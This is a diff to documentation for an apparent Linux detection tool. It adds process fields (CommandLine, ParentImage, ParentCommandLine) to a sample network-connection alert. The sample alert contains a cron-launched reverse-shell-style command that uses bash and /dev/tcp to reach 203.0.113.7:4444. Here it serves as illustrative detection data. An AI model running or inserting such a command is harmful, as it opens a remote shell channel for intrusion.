@@ -172,7 +172,10 @@ Most `rule_*` fields are left out here and in the next example.
   "SourcePort": "0",
   "DestinationIp": "203.0.113.7",
   "DestinationPort": "4444",
-  "DestinationHostname": ""
+  "DestinationHostname": "",
+  "CommandLine": "bash -c </dev/tcp/203.0.113.7/4444",
+  "ParentImage": "/usr/sbin/cron",
+  "ParentCommandLine": "/usr/sbin/cron -f"
 }
 ```
 
@@ -269,6 +272,8 @@ The alert also carries all fields of the event itself. The names follow what the
 
 `SourcePort` is `0` for an outbound connection whose port the kernel hasn't chosen yet.
 
+Alerts on file creations, network connections and BPF program loading also have `CommandLine`, `ParentImage` and `ParentCommandLine`, which rules and IOCs can't match on. See [Detection](detection.md#the-process-behind-an-alert).
+
 ### auditd-style records
 
 The fields are named as in auditd's own log. `type` is the record type.
@@ -282,7 +287,7 @@ The fields are named as in auditd's own log. `type` is the record type.
 | `SERVICE_STOP` | `unit`, `res` |
 | `ADD_USER` | `acct`, `res` |
 
-Alerts on these records also have `CommandLine`, `ParentImage`, `ParentCommandLine` and `audit_rule`, which rules can't match on. See [Detection](detection.md#alerts-on-auditd-style-records).
+Alerts on these records also have `CommandLine`, `ParentImage`, `ParentCommandLine` and `audit_rule`, which rules can't match on. See [Detection](detection.md#the-process-behind-an-alert).
 
 Records read from a real auditd log (`--audit-mode auditd`) don't have these added fields.
 
